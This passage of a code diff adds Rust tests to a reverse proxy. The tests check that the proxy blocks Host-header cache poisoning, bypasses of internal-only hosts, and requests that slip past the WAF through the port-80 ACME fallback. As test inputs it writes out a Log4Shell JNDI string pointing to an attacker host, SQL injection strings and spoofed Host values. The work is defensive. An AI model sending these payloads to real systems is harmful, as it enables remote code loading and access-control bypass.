@@ -473,6 +473,68 @@ async fn per_user_vary_is_still_never_stored() {
     }
 }
 
+/// A `Vary` naming a header zion writes for the origin (`X-Real-IP`, `X-Forwarded-For`, ...)
+/// is never stored: the origin chose the response by what zion sent, the key would be built
+/// from what the client sent. A browser sends no `X-Real-IP`, so with `Vary: X-Real-IP` the first
+/// client's answer (its address, its location) was served to every other client as a `HIT`.
+#[tokio::test]
+async fn a_vary_on_a_header_zion_writes_for_the_origin_is_never_stored() {
+    for (n, vary) in [
+        "X-Real-IP",
+        "X-Forwarded-For",
+        "X-Forwarded-Host",
+        "Forwarded",
+        "Via",
+    ]
+    .iter()
+    .enumerate()
+    {
+        let (o, st) = rig(vary).await;
+        // a path of its own per case: the route cache is thread-local and keyed by path
+        let uri = format!("/fw{n}");
+        for _ in 0..3 {
+            let (c, _) = fetch(&st, &uri, &[]).await;
+            assert_eq!(c, "BYPASS", "Vary: {vary}");
+            settle().await;
+        }
+        assert_eq!(
+            hits(&o),
+            3,
+            "Vary: {vary}: every request must reach the origin"
+        );
+    }
+}
+
+/// zion sends the origin `X-Forwarded-Proto: https` on every request it caches, whatever the
+/// client sent, so a response that varies on it was chosen by a value every client shares. It is
+/// stored and served as a `HIT`. Kept out of the cache with the headers above, every request to
+/// an origin that sends `Vary: X-Forwarded-Proto` (an app behind a TLS-terminating proxy) went to
+/// the origin, where the first one used to be stored.
+#[tokio::test]
+async fn a_vary_on_x_forwarded_proto_is_cached() {
+    let (o, st) = rig("Accept-Encoding, X-Forwarded-Proto").await;
+    let mut answers = Vec::new();
+    for _ in 0..3 {
+        answers.push(fetch(&st, "/xfp", &[]).await.0);
+        settle().await;
+    }
+    assert_eq!(
+        (answers, hits(&o)),
+        (vec!["MISS".to_string(), "HIT".into(), "HIT".into()], 1),
+        "Vary: X-Forwarded-Proto"
+    );
+    assert_eq!(
+        seen(&o, "x-forwarded-proto").as_deref(),
+        Some("https"),
+        "what the origin chose by"
+    );
+    // keyed on what the client sent: a client that sends a value has a variant of its own, and
+    // the origin is told `https` all the same
+    let (c, _) = fetch(&st, "/xfp", &[("x-forwarded-proto", "http")]).await;
+    assert_eq!((c.as_str(), hits(&o)), ("MISS", 2));
+    assert_eq!(seen(&o, "x-forwarded-proto").as_deref(), Some("https"));
+}
+
 #[tokio::test]
 async fn the_number_of_variants_per_key_is_bounded() {
     let (o, st) = rig("X-Foo").await;
@@ -1788,8 +1850,10 @@ async fn a_trusted_proxy_peer_keeps_its_headers() {
 #[tokio::test]
 async fn the_port_80_acme_fallback_strips_them_too() {
     let (o, st) = rig("").await;
+    let mut headers = hostile_headers();
+    headers.push(("host", "example.test"));
     let resp = crate::accept::handle_http(
-        get("/.well-known/acme-challenge/tok", &hostile_headers()),
+        get("/.well-known/acme-challenge/tok", &headers),
         st.clone(),
         "203.0.113.9:1".parse::<SocketAddr>().unwrap(),
     )
@@ -1816,7 +1880,7 @@ async fn the_port_80_acme_fallback_forwards_no_path_the_route_refuses() {
         "/.well-known/acme-challenge/tok;x",
     ] {
         let resp = crate::accept::handle_http(
-            get(p, &[]),
+            get(p, &[("host", "example.test")]),
             st.clone(),
             "203.0.113.9:1".parse::<SocketAddr>().unwrap(),
         )
@@ -1957,7 +2021,11 @@ async fn the_port_80_acme_fallback_applies_the_header_policy_too() {
     let resp = crate::accept::handle_http(
         get(
             "/.well-known/acme-challenge/tok",
-            &[("x-middleware-subrequest", "middleware"), ("x-debug", "1")],
+            &[
+                ("host", "example.test"),
+                ("x-middleware-subrequest", "middleware"),
+                ("x-debug", "1"),
+            ],
         ),
         st.clone(),
         "203.0.113.9:1".parse::<SocketAddr>().unwrap(),
@@ -1969,7 +2037,10 @@ async fn the_port_80_acme_fallback_applies_the_header_policy_too() {
     assert_eq!(seen(&o, "x-middleware-subrequest"), None);
     assert_eq!(seen(&o, "x-debug"), None);
     let resp = crate::accept::handle_http(
-        get("/.well-known/acme-challenge/tok", &[("__proto__", "x")]),
+        get(
+            "/.well-known/acme-challenge/tok",
+            &[("host", "example.test"), ("__proto__", "x")],
+        ),
         st.clone(),
         "203.0.113.9:1".parse::<SocketAddr>().unwrap(),
     )
@@ -3466,6 +3537,48 @@ cache_profile = "c"
     assert_eq!(fetch(&st, "/t", &[("host", "one.test")]).await.0, "MISS");
 }
 
+/// A target with an authority (absolute-form, or an HTTP/2 `:authority` sent with a `host` field)
+/// names the request's host (RFC 9112 §3.2.2), and zion routes and keys the request on it. The
+/// origin was told the `Host` header's instead: `GET http://shop.test/` with `Host: evil.test`
+/// stored the page the origin built for evil.test (its links, its scripts) under shop.test's key,
+/// and every later client of shop.test was served it as a `HIT`. Such a request now gets a `400`
+/// before routing (the one-authority gate), and one whose `Host` names the same host in another
+/// spelling tells the origin the target's, the authority the entry is keyed under.
+#[tokio::test]
+async fn the_origin_is_told_the_host_the_entry_is_keyed_under() {
+    let (p, hits) = named_origin("O").await;
+    let st = hosts_state(
+        r#"
+[[route]]
+path = "/{*rest}"
+upstream = "o"
+mode = "static_cache"
+cache_profile = "c"
+"#,
+        &format!("o = \"http://127.0.0.1:{p}\""),
+    );
+    for (n, target) in ["http://shop.test", "https://shop.test"].iter().enumerate() {
+        let path = format!("/abs{n}");
+        // two hosts: refused, so nothing reaches the origin or the cache
+        let refused = body_for(&st, &format!("{target}{path}"), &[("host", "evil.test")]).await;
+        assert_eq!(refused.0, 400, "{target}{path} with Host: evil.test");
+        // one host, spelled `SHOP.test` in the target: the origin is told the target's spelling
+        let upper = target.replace("shop", "SHOP");
+        let planted = fetch(&st, &format!("{upper}{path}"), &[("host", "shop.test")]).await;
+        settle().await;
+        let served = fetch(&st, &path, &[("host", "shop.test")]).await;
+        assert_eq!(
+            (
+                (planted.0.as_str(), planted.1.as_str()),
+                (served.0.as_str(), served.1.as_str())
+            ),
+            (("MISS", "O:SHOP.test"), ("HIT", "O:SHOP.test")),
+            "{upper}{path} with Host: shop.test, then {path} with Host: shop.test"
+        );
+    }
+    assert_eq!(hits.load(Ordering::Relaxed), 2);
+}
+
 async fn send_host(st: &Arc<AppState>, method: Method, uri: &str, host: &str) -> u16 {
     let req = Request::builder()
         .method(method)
@@ -3602,6 +3715,64 @@ async fn a_websocket_upgrade_reaches_the_upstream_with_host_and_an_origin_form_t
     assert!(lower.contains("x-forwarded-host: app.test"), "{head}");
 }
 
+/// An upstream that declines the upgrade answers with its own headers: its `Alt-Svc` names its
+/// own alternatives and is not passed on, on the WebSocket path as on every other (zion's own
+/// with `--features http3`, none without it).
+#[tokio::test]
+async fn a_declined_websocket_upgrade_does_not_pass_the_origins_alt_svc_on() {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    tokio::spawn(async move {
+        while let Ok((mut c, _)) = listener.accept().await {
+            tokio::spawn(async move {
+                let mut buf = Vec::new();
+                let mut chunk = [0u8; 4096];
+                while !buf.windows(4).any(|w| w == b"\r\n\r\n") {
+                    match c.read(&mut chunk).await {
+                        Ok(0) | Err(_) => return,
+                        Ok(n) => buf.extend_from_slice(&chunk[..n]),
+                    }
+                }
+                let _ = c
+                    .write_all(
+                        b"HTTP/1.1 426 Upgrade Required\r\nAlt-Svc: h3=\":9443\"; ma=60\r\n\
+                          X-Origin-Thing: kept\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                    )
+                    .await;
+            });
+        }
+    });
+    let st = hosts_state(
+        "[[route]]\npath = \"/{*rest}\"\nupstream = \"w\"\n",
+        &format!("w = \"http://127.0.0.1:{port}\""),
+    );
+    let resp = process_request(
+        ws_request("/chat"),
+        st.clone(),
+        "203.0.113.9:1".parse::<SocketAddr>().unwrap(),
+        false,
+    )
+    .await
+    .unwrap();
+    assert_eq!(resp.status().as_u16(), 426);
+    assert_eq!(
+        resp.headers().get("x-origin-thing").unwrap(),
+        "kept",
+        "the origin's answer"
+    );
+    let alt_svc: Vec<&str> = resp
+        .headers()
+        .get_all("alt-svc")
+        .iter()
+        .map(|v| v.to_str().unwrap())
+        .collect();
+    #[cfg(feature = "http3")]
+    assert_eq!(alt_svc, [crate::quic::ALT_SVC_H3.to_str().unwrap()]);
+    #[cfg(not(feature = "http3"))]
+    assert!(alt_svc.is_empty(), "the origin's Alt-Svc: {alt_svc:?}");
+}
+
 // ── [upstream.x] preserve_host (ADR-0024) ───────────────────────────────────
 
 /// An origin answering `host=<Host>` with `cache_control`; counts its requests.
@@ -3717,6 +3888,388 @@ async fn preserve_host_sends_the_clients_host_in_every_mode() {
     }
 }
 
+// ── one authority per request: the target's and the Host header must agree ───
+// Routing, the route's policy and the response-cache key read the request target's authority
+// (`security::request_host`, authority first); the upstream is told the client's `Host` header
+// (`X-Forwarded-Host`, and `Host` under `preserve_host`). A client that sends both and makes
+// them differ (an HTTP/1.1 absolute-form target plus `Host`, HTTP/2 `:authority` plus a `host`
+// field) had a request decided as one host and served as another. It is refused with 400
+// before routing. (HTTP/3 never got that far: the `h3` crate resets a request stream whose
+// `:authority` and `host` differ by a byte.) These model the absolute-form / `:authority`
+// request the way hyper hands it over: a URI with an authority, and the `Host` header beside
+// it, at the default HTTP/1.1 version; the same gate runs for every protocol.
+
+/// An origin that answers from `X-Forwarded-Host` (a multi-tenant app; Rack and Rails honour it
+/// by default) must not have its answer for one host filed under another host's cache key.
+#[tokio::test]
+async fn a_host_that_disagrees_with_the_target_authority_cannot_poison_the_cache() {
+    let (p, hits) = named_origin("O").await;
+    let st = hosts_state(
+        r#"
+[[route]]
+path = "/{*rest}"
+upstream = "o"
+mode = "static_cache"
+cache_profile = "c"
+"#,
+        &format!("o = \"http://127.0.0.1:{p}\""),
+    );
+    // Attacker: the absolute-form target names the victim's host, the Host header the
+    // attacker's. Keyed under www.victim.example, the origin would answer for attacker.example.
+    // The second has the same host in both but a Host port that is not a port: the gate took
+    // it for the default port, so it was keyed as www.victim.example while the origin was told
+    // `www.victim.example:x`.
+    let mut attackers = Vec::new();
+    for host in ["attacker.example", "www.victim.example:x"] {
+        let answer = body_for(&st, "http://www.victim.example/p", &[("host", host)]).await;
+        attackers.push((host, answer));
+    }
+    settle().await;
+    // Victim: an ordinary HTTP/1.1 browser, origin-form target, its own host.
+    let (victim_cache, victim_body) = fetch(&st, "/p", &[("host", "www.victim.example")]).await;
+    assert_eq!(
+        victim_body, "O:www.victim.example",
+        "the victim must get the origin's answer for its own host, not one the attacker's \
+         request filed under its key (cache {victim_cache:?}; the attackers got {attackers:?})"
+    );
+    for (host, (status, _)) in &attackers {
+        assert_eq!(
+            *status, 400,
+            "Host {host:?}: the disagreeing request is refused"
+        );
+    }
+    assert_eq!(
+        hits.load(Ordering::Relaxed),
+        1,
+        "only the victim's request reached the origin"
+    );
+    // A target that names the same host as its Host header is served as usual.
+    assert_eq!(
+        body_for(
+            &st,
+            "http://WWW.victim.example:80/p",
+            &[("host", "www.victim.example")]
+        )
+        .await,
+        (200, "O:www.victim.example".to_string())
+    );
+}
+
+/// Two host-bound routes share one `preserve_host` backend; one host is `internal_only`. A
+/// request whose target names the open host and whose Host names the protected one must not
+/// reach the protected host with the open host's (absent) policy.
+#[tokio::test]
+async fn a_host_that_disagrees_with_the_target_authority_cannot_reach_an_internal_only_host() {
+    let (port, hits) = host_echo_origin("no-store").await;
+    let toml = format!(
+        r#"
+[server]
+listen_http = "127.0.0.1:0"
+listen_https = "127.0.0.1:0"
+[tls]
+cert_path = "/c"
+key_path = "/k"
+[upstream.u]
+urls = ["http://127.0.0.1:{port}"]
+preserve_host = true
+[[route]]
+path = "/{{*rest}}"
+hosts = ["public.example"]
+upstream = "u"
+mode = "standard"
+[[route]]
+path = "/{{*rest}}"
+hosts = ["admin.example"]
+upstream = "u"
+mode = "standard"
+internal_only = true
+"#
+    );
+    let st = AppState::for_tests(&toml::from_str::<ZionConfig>(&toml).expect("config parses"));
+    // Control: the protected host refuses this (non-internal) client, by Host or by target.
+    assert_eq!(
+        body_for(&st, "/p", &[("host", "admin.example")]).await.0,
+        403,
+        "internal_only must refuse a non-internal client"
+    );
+    assert_eq!(
+        body_for(&st, "https://admin.example/p", &[]).await.0,
+        403,
+        "and an HTTP/2 client that names it in :authority"
+    );
+    // Attack: target = the open host, Host = the protected host.
+    let (code, body) = body_for(&st, "http://public.example/p", &[("host", "admin.example")]).await;
+    assert!(
+        !body.contains("admin.example"),
+        "a request routed by the open host's policy reached the internal_only host on the \
+         shared backend (status {code}, upstream saw {body:?})"
+    );
+    assert_eq!(code, 400, "the disagreeing request is refused");
+    assert_eq!(
+        hits.load(Ordering::Relaxed),
+        0,
+        "nothing reached the backend"
+    );
+    // The open host, named the same way in both, is served as itself.
+    assert_eq!(
+        body_for(
+            &st,
+            "http://public.example/p",
+            &[("host", "public.example")]
+        )
+        .await,
+        (200, "host=public.example".to_string())
+    );
+}
+
+/// A shared route and an `internal_only` host-bound route on one `preserve_host` backend. Routing
+/// keyed an authority whose port is not a port (`admin.example:x`, `:+443`, `:1:2`) by its whole
+/// text, which no host group matches, so the request got the shared route, while the upstream
+/// cuts the host at the first `:` (nginx) and served the protected host. Such an authority is
+/// refused, as a target and as a `Host`. An empty port is the scheme's default (RFC 3986 §6.2.3):
+/// `admin.example:` names the protected host, and gets its policy.
+#[tokio::test]
+async fn an_authority_whose_port_is_not_a_port_cannot_reach_an_internal_only_host() {
+    let (port, hits) = host_echo_origin("no-store").await;
+    let toml = format!(
+        r#"
+[server]
+listen_http = "127.0.0.1:0"
+listen_https = "127.0.0.1:0"
+[tls]
+cert_path = "/c"
+key_path = "/k"
+[upstream.u]
+urls = ["http://127.0.0.1:{port}"]
+preserve_host = true
+[[route]]
+path = "/{{*rest}}"
+upstream = "u"
+mode = "standard"
+[[route]]
+path = "/{{*rest}}"
+hosts = ["admin.example"]
+upstream = "u"
+mode = "standard"
+internal_only = true
+"#
+    );
+    let st = AppState::for_tests(&toml::from_str::<ZionConfig>(&toml).expect("config parses"));
+    // Control: the shared route serves any other host; the protected host refuses this
+    // (non-internal) client.
+    assert_eq!(
+        body_for(&st, "/p", &[("host", "www.example")]).await,
+        (200, "host=www.example".to_string())
+    );
+    assert_eq!(
+        body_for(&st, "/p", &[("host", "admin.example")]).await.0,
+        403
+    );
+    let served = hits.load(Ordering::Relaxed);
+    assert_eq!(
+        served, 1,
+        "only the shared-route control reached the backend"
+    );
+
+    // (target, Host): an HTTP/1.1 absolute-form target or an HTTP/2 `:authority` with a `host`
+    // field, the target alone (HTTP/2, HTTP/3), and an origin-form `Host`.
+    let empty_port: &[(&str, Option<&str>)] = &[
+        ("https://admin.example:/p", Some("admin.example")),
+        ("https://admin.example:/p", None),
+        ("/p", Some("admin.example:")),
+        ("https://admin.example/p", Some("admin.example:")),
+    ];
+    for (uri, host) in empty_port {
+        let headers: Vec<(&str, &str)> = host.iter().map(|h| ("host", *h)).collect();
+        let (code, body) = body_for(&st, uri, &headers).await;
+        assert_eq!(
+            code, 403,
+            "{uri} with Host {host:?} names the protected host and gets its policy (upstream \
+             saw {body:?})"
+        );
+    }
+    let not_a_port: &[(&str, Option<&str>)] = &[
+        ("https://admin.example:x/p", Some("admin.example")),
+        ("https://admin.example:+443/p", Some("admin.example")),
+        ("https://admin.example:x/p", None),
+        ("https://admin.example:99999/p", None),
+        ("https://admin.example/p", Some("admin.example:x")),
+        ("/p", Some("admin.example:x")),
+        ("/p", Some("admin.example:+443")),
+        ("/p", Some("admin.example:443:443")),
+        ("/p", Some("admin.example:99999")),
+    ];
+    for (uri, host) in not_a_port {
+        let headers: Vec<(&str, &str)> = host.iter().map(|h| ("host", *h)).collect();
+        let (code, body) = body_for(&st, uri, &headers).await;
+        assert!(
+            !body.contains("admin.example"),
+            "{uri} with Host {host:?} got the shared route and reached the internal_only host \
+             (status {code}, upstream saw {body:?})"
+        );
+        assert_eq!(code, 400, "{uri} with Host {host:?} is refused");
+    }
+    assert_eq!(
+        hits.load(Ordering::Relaxed),
+        served,
+        "nothing after the control reached the backend"
+    );
+}
+
+/// A shared route, a public `*.example.com` wildcard and two `internal_only` hosts, all on one
+/// `preserve_host` backend. Routing keyed an authority with a byte no host name has
+/// (`admin.example,x`, `x<TAB>admin.example`) by its whole text: no exact group matched it, so
+/// it got the shared route, or the wildcard whose suffix it ends with. The upstream reads
+/// `X-Forwarded-Host` as a list (Express 5 keeps the part before the first `,`) and served the
+/// protected host. Such an authority is refused, as a target, as a `Host`, and as both.
+#[tokio::test]
+async fn an_authority_with_a_list_separator_cannot_reach_an_internal_only_host() {
+    let (port, hits) = host_echo_origin("no-store").await;
+    let toml = format!(
+        r#"
+[server]
+listen_http = "127.0.0.1:0"
+listen_https = "127.0.0.1:0"
+[tls]
+cert_path = "/c"
+key_path = "/k"
+[upstream.u]
+urls = ["http://127.0.0.1:{port}"]
+preserve_host = true
+[[route]]
+path = "/{{*rest}}"
+upstream = "u"
+mode = "standard"
+[[route]]
+path = "/{{*rest}}"
+hosts = ["*.example.com"]
+upstream = "u"
+mode = "standard"
+[[route]]
+path = "/{{*rest}}"
+hosts = ["admin.example", "admin.example.com"]
+upstream = "u"
+mode = "standard"
+internal_only = true
+"#
+    );
+    let st = AppState::for_tests(&toml::from_str::<ZionConfig>(&toml).expect("config parses"));
+    // Controls: the shared route and the wildcard serve their hosts; the protected hosts
+    // refuse this (non-internal) client.
+    assert_eq!(
+        body_for(&st, "/p", &[("host", "www.example")]).await,
+        (200, "host=www.example".to_string())
+    );
+    assert_eq!(
+        body_for(&st, "/p", &[("host", "x.example.com")]).await,
+        (200, "host=x.example.com".to_string())
+    );
+    for host in ["admin.example", "admin.example.com"] {
+        assert_eq!(
+            body_for(&st, "/p", &[("host", host)]).await.0,
+            403,
+            "{host}"
+        );
+    }
+    let served = hits.load(Ordering::Relaxed);
+    assert_eq!(served, 2, "only the two open controls reached the backend");
+
+    // (target, Host): an origin-form `Host`, an HTTP/2 or HTTP/3 `:authority` alone, and an
+    // absolute-form target with the same text in `Host`.
+    let cases: &[(&str, Option<&str>)] = &[
+        ("/p", Some("admin.example,x")),
+        ("/p", Some("admin.example, x")),
+        ("/p", Some("x,admin.example")),
+        ("/p", Some("admin.example;x")),
+        ("/p", Some("x\tadmin.example")),
+        ("/p", Some("admin.example,x:443")),
+        ("/p", Some("[admin.example]")),
+        ("/p", Some("admin.example.com,x.example.com")),
+        ("https://admin.example,x/p", None),
+        ("https://admin.example.com,x.example.com/p", None),
+        ("http://admin.example,x/p", Some("admin.example,x")),
+    ];
+    for (uri, host) in cases {
+        let headers: Vec<(&str, &str)> = host.iter().map(|h| ("host", *h)).collect();
+        let (code, body) = body_for(&st, uri, &headers).await;
+        assert!(
+            !body.contains("admin.example"),
+            "{uri} with Host {host:?} got an open route and reached the internal_only host \
+             (status {code}, upstream saw {body:?})"
+        );
+        assert_eq!(code, 400, "{uri} with Host {host:?} is refused");
+    }
+    assert_eq!(
+        hits.load(Ordering::Relaxed),
+        served,
+        "nothing after the controls reached the backend"
+    );
+}
+
+/// The `:80` ACME fallback routes by the target's authority and forwards on its own, outside
+/// the HTTPS pipeline: it refuses a request whose Host disagrees with it the same way.
+#[tokio::test]
+async fn the_port_80_acme_fallback_refuses_a_host_that_disagrees_with_the_target_authority() {
+    let (port, hits) = host_echo_origin("no-store").await;
+    let st = preserve_state(
+        "standard",
+        &format!("\"http://127.0.0.1:{port}\""),
+        true,
+        "",
+    );
+    let on_80 = |uri: &'static str, host: &'static str| {
+        let st = st.clone();
+        async move {
+            let resp = crate::accept::handle_http(
+                get(uri, &[("host", host)]),
+                st,
+                "203.0.113.9:1".parse::<SocketAddr>().unwrap(),
+            )
+            .await
+            .unwrap();
+            let status = resp.status().as_u16();
+            let body = resp.into_body().collect().await.unwrap().to_bytes();
+            (status, String::from_utf8_lossy(&body).into_owned())
+        }
+    };
+    assert_eq!(
+        on_80(
+            "http://other.example/.well-known/acme-challenge/tok",
+            "app.example"
+        )
+        .await
+        .0,
+        400
+    );
+    // and an authority whose port is not a port, or whose host is not a host name, as a
+    // target or as the Host
+    for (uri, host) in [
+        (
+            "http://app.example:x/.well-known/acme-challenge/tok",
+            "app.example",
+        ),
+        ("/.well-known/acme-challenge/tok", "app.example:x"),
+        ("/.well-known/acme-challenge/tok", "app.example,x"),
+        ("/.well-known/acme-challenge/tok", "x\tapp.example"),
+        (
+            "http://app.example,x/.well-known/acme-challenge/tok",
+            "app.example,x",
+        ),
+    ] {
+        assert_eq!(on_80(uri, host).await.0, 400, "{uri} with Host {host:?}");
+    }
+    assert_eq!(hits.load(Ordering::Relaxed), 0, "nothing was forwarded");
+    assert_eq!(
+        on_80(
+            "http://app.example/.well-known/acme-challenge/tok",
+            "app.example"
+        )
+        .await,
+        (200, "host=app.example".to_string()),
+        "the same authority twice is forwarded as usual"
+    );
+}
+
 #[tokio::test]
 async fn preserve_host_survives_a_pool_failover() {
     let (port, _) = host_echo_origin("no-store").await;
@@ -3759,6 +4312,57 @@ async fn a_background_refresh_sends_the_clients_host_too() {
     // what the refresh stored is what the origin answered to the client's Host
     let (_, body) = body_for(&st, "/r", &h).await;
     assert_eq!(body, "host=app.example", "the refreshed entry");
+    assert_eq!(hits.load(Ordering::Relaxed), 2);
+}
+
+/// A background refresh goes out with the target and the `Host` of the request that found the
+/// entry stale. An absolute-form target named the entry's host while its `Host` named another:
+/// the refresh told the origin the `Host` header's, and the answer for that host replaced the
+/// entry of the target's, inside the window, without waiting for a miss. Such a request now gets
+/// a `400` before the cache and starts no refresh; one whose target and `Host` name the same host
+/// in two spellings has its refresh tell the origin the target's.
+#[tokio::test]
+async fn a_background_refresh_tells_the_origin_the_host_of_the_entry_it_refreshes() {
+    let (port, hits) = host_echo_origin("public, max-age=1, stale-while-revalidate=30").await;
+    let st = preserve_state(
+        "static_cache",
+        &format!("\"http://127.0.0.1:{port}\""),
+        true,
+        "",
+    );
+    let shop = [("host", "shop.example")];
+    assert_eq!(body_for(&st, "/sw", &shop).await.1, "host=shop.example");
+    settle().await;
+    tokio::time::sleep(Duration::from_millis(1300)).await;
+    // stale, but two hosts: refused, and no refresh starts
+    assert_eq!(
+        body_for(&st, "http://shop.example/sw", &[("host", "evil.example")])
+            .await
+            .0,
+        400
+    );
+    settle().await;
+    assert_eq!(
+        hits.load(Ordering::Relaxed),
+        1,
+        "a refused request refreshed"
+    );
+    // stale: served at once, and refreshed with this request's target and Host
+    assert_eq!(
+        body_for(&st, "http://SHOP.example/sw", &shop).await.1,
+        "host=shop.example"
+    );
+    let deadline = std::time::Instant::now() + Duration::from_secs(5);
+    while hits.load(Ordering::Relaxed) < 2 {
+        assert!(std::time::Instant::now() < deadline, "no refresh");
+        tokio::time::sleep(Duration::from_millis(20)).await;
+    }
+    settle().await;
+    assert_eq!(
+        body_for(&st, "/sw", &shop).await.1,
+        "host=SHOP.example",
+        "the refreshed entry of shop.example, refreshed with the target's spelling"
+    );
     assert_eq!(hits.load(Ordering::Relaxed), 2);
 }
 
@@ -4926,4 +5530,573 @@ upstream = "a"
     assert_eq!(status(st.clone(), "193.205.0.1").await, 200);
     // One /24 further the table still answers.
     assert_eq!(status(st.clone(), "193.205.1.1").await, 403);
+}
+
+// ── the :80 ACME fallback forwards nothing the HTTPS pipeline would refuse ──
+
+/// What a recording origin saw: (method, path and query, body length).
+type Seen = Arc<Mutex<Vec<(String, String, usize)>>>;
+
+/// An origin that reads every body whole and records what reached it.
+async fn recording_origin() -> (u16, Seen) {
+    let seen: Seen = Arc::new(Mutex::new(Vec::new()));
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let port = listener.local_addr().unwrap().port();
+    let s = seen.clone();
+    tokio::spawn(async move {
+        loop {
+            let Ok((stream, _)) = listener.accept().await else {
+                return;
+            };
+            let s = s.clone();
+            tokio::spawn(async move {
+                let svc = hyper::service::service_fn(move |req: Request<hyper::body::Incoming>| {
+                    let s = s.clone();
+                    async move {
+                        let method = req.method().to_string();
+                        let target = req
+                            .uri()
+                            .path_and_query()
+                            .map(|p| p.as_str().to_string())
+                            .unwrap_or_default();
+                        let len = req
+                            .into_body()
+                            .collect()
+                            .await
+                            .map(|b| b.to_bytes().len())
+                            .unwrap_or(usize::MAX);
+                        s.lock().unwrap().push((method, target, len));
+                        Ok::<_, std::convert::Infallible>(Response::new(Full::new(
+                            Bytes::from_static(b"upstream"),
+                        )))
+                    }
+                });
+                let _ = hyper::server::conn::http1::Builder::new()
+                    .serve_connection(TokioIo::new(stream), svc)
+                    .await;
+            });
+        }
+    });
+    (port, seen)
+}
+
+/// A request to `api.example.com` with `method`, an optional content type and a body (with its
+/// `Content-Length` when it is not empty).
+fn api_request(method: &str, uri: &str, ct: Option<&str>, body: Vec<u8>) -> Request<ReqBody> {
+    let mut b = Request::builder()
+        .method(Method::from_bytes(method.as_bytes()).unwrap())
+        .uri(uri)
+        .header("host", "api.example.com");
+    if let Some(ct) = ct {
+        b = b.header("content-type", ct);
+    }
+    if !body.is_empty() {
+        b = b.header("content-length", body.len().to_string());
+    }
+    b.body(Full::new(Bytes::from(body)).map_err(|n| match n {}).boxed())
+        .unwrap()
+}
+
+/// A state with `rest` after the listeners and TLS, `{port}` in it replaced by `port`.
+fn acme_state(port: u16, rest: &str) -> Arc<AppState> {
+    let toml = format!(
+        "[server]\nlisten_http = \"127.0.0.1:0\"\nlisten_https = \"127.0.0.1:0\"\n\
+         [tls]\ncert_path = \"/c\"\nkey_path = \"/k\"\n{}",
+        rest.replace("{port}", &port.to_string())
+    );
+    AppState::for_tests(&toml::from_str::<ZionConfig>(&toml).expect("config parses"))
+}
+
+/// What the upstream received for one request: (method, path and query, body length).
+type Reached = Option<(String, String, usize)>;
+
+/// The status the :80 handler answers `req` with, and what the upstream received for it.
+async fn via_port_80(st: &Arc<AppState>, seen: &Seen, req: Request<ReqBody>) -> (u16, Reached) {
+    let before = seen.lock().unwrap().len();
+    let peer = "203.0.113.9:1".parse::<SocketAddr>().unwrap();
+    let resp = crate::accept::handle_http(req, st.clone(), peer)
+        .await
+        .unwrap();
+    let status = resp.status().as_u16();
+    let _ = resp.into_body().collect().await;
+    (status, seen.lock().unwrap().get(before).cloned())
+}
+
+/// The status the HTTPS pipeline answers `req` with, and what the upstream received for it.
+async fn via_pipeline(st: &Arc<AppState>, seen: &Seen, req: Request<ReqBody>) -> (u16, Reached) {
+    let before = seen.lock().unwrap().len();
+    let peer = "203.0.113.9:1".parse::<SocketAddr>().unwrap();
+    let resp = process_request(req, st.clone(), peer, false).await.unwrap();
+    let status = resp.status().as_u16();
+    let _ = resp.into_body().collect().await;
+    (status, seen.lock().unwrap().get(before).cloned())
+}
+
+/// The plaintext :80 ACME-challenge fallback (`accept::handle_http`) forwards a challenge path
+/// with no live token to the matched route's upstream, outside the HTTPS pipeline. A route with
+/// a WAF profile or restrictions must not be reached that way: the request is redirected to
+/// HTTPS, where they apply. The route is the shipped `examples/multi-site.toml` api route
+/// (host-bound catch-all, `waf_profile = "strict"`, CORS, no auth), plus `methods = ["GET",
+/// "POST"]` and a 1 MiB body cap in the profile.
+///
+/// Each case is first sent through the HTTPS pipeline, which must refuse it (the control: the
+/// payload IS something this route blocks), then through the :80 handler, which must redirect
+/// it and never forward it. Before the fix all six reached the upstream with a 200.
+#[tokio::test]
+async fn the_port_80_acme_fallback_does_not_skip_the_route_waf_and_restrictions() {
+    let (port, seen) = recording_origin().await;
+    let st = acme_state(
+        port,
+        r#"
+[upstreams]
+api = "http://127.0.0.1:{port}"
+
+[waf_profile.strict]
+max_body_mb = 1
+max_depth = 10
+deny_unknown_content_types = true
+
+[[route]]
+hosts = ["api.example.com"]
+path = "/{*rest}"
+upstream = "api"
+waf_profile = "strict"
+methods = ["GET", "POST"]
+cors = { allowed_origins = ["https://app.example.com"], allowed_headers = ["Content-Type", "Authorization"], max_age = 86400 }
+"#,
+    );
+
+    let mut json_big = b"{\"k\":\"".to_vec();
+    json_big.extend_from_slice(&vec![b'a'; 2 * 1024 * 1024]);
+    json_big.extend_from_slice(b"\"}");
+    #[allow(clippy::type_complexity)]
+    let cases: Vec<(&str, &str, &str, Option<&str>, Vec<u8>)> = vec![
+        (
+            "WAF: Log4Shell in the query",
+            "GET",
+            "/.well-known/acme-challenge/x?q=%24%7Bjndi:ldap://attacker.example/a%7D",
+            None,
+            vec![],
+        ),
+        (
+            "WAF: SQLi in the query",
+            "GET",
+            "/.well-known/acme-challenge/x?id=1%27%20OR%201=1--",
+            None,
+            vec![],
+        ),
+        (
+            "WAF: SQLi body with a content type the profile refuses",
+            "POST",
+            "/.well-known/acme-challenge/x",
+            Some("text/plain"),
+            b"id=1' OR 1=1-- ".to_vec(),
+        ),
+        (
+            "WAF body cap: 2 MiB JSON over max_body_mb = 1",
+            "POST",
+            "/.well-known/acme-challenge/x",
+            Some("application/json"),
+            json_big,
+        ),
+        (
+            "route restriction: DELETE, methods = [GET, POST]",
+            "DELETE",
+            "/.well-known/acme-challenge/x",
+            None,
+            vec![],
+        ),
+        (
+            "global method whitelist: TRACE",
+            "TRACE",
+            "/.well-known/acme-challenge/x",
+            None,
+            vec![],
+        ),
+    ];
+
+    let mut leaks = Vec::new();
+    for (label, method, uri, ct, body) in cases {
+        let req = api_request(method, uri, ct, body.clone());
+        let (s443, reached) = via_pipeline(&st, &seen, req).await;
+        assert!(
+            s443 >= 400 && reached.is_none(),
+            "control failed for {label}: :443 answered {s443} or forwarded it"
+        );
+        let (s80, reached) = via_port_80(&st, &seen, api_request(method, uri, ct, body)).await;
+        if s80 != 301 || reached.is_some() {
+            leaks.push(format!(
+                "{label}: :443 refused with {s443}; :80 answered {s80}, the upstream received \
+                 {reached:?}"
+            ));
+        }
+    }
+    assert!(
